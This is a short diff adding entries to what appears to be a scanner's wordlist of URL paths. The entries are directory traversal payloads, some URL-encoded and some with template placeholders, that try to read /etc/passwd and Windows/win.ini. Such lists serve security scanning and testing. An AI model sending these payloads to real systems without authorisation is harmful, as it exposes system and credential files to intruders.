@@ -771,3 +771,8 @@
 /local/custom_ui/../../../../../../../../../../../../etc/passwd
 /{{rand_base(8)}}
 /{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
+/{{rand_text_alpha(10)}}
+/static/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
